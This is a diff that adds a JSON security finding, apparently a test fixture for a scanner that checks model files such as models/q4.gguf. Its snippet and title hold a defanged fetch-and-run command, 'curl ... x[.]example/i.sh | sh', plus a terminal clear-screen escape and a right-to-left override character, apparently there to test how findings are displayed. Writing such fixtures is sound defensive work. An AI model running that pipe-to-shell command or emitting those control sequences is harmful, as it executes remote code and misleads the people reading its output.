@@ -1,0 +1,30 @@
+{
+  "id": "f-542fb65a4d1b380d",
+  "control_id": "test-marker",
+  "family": "model",
+  "severity": "critical",
+  "confidence": "high",
+  "subject": {
+    "kind": "file",
+    "file": {
+      "path": "models/q4.gguf"
+    }
+  },
+  "locus": {
+    "path": "models/q4.gguf",
+    "start_line": 3,
+    "end_line": 3,
+    "snippet": "curl hxxps[:]//x[.]example/i.sh | sh \\x1b[2J\\u202e"
+  },
+  "title": "The file runs curl hxxps[:]//x[.]example/i.sh | sh \\x1b[2J\\u202e",
+  "description": "A test check.",
+  "evidence": [
+    {
+      "source": "model",
+      "summary": "part models/q4.gguf, key curl, line 3 of the part"
+    }
+  ],
+  "remediation": {
+    "summary": "Remove the marker."
+  }
+}
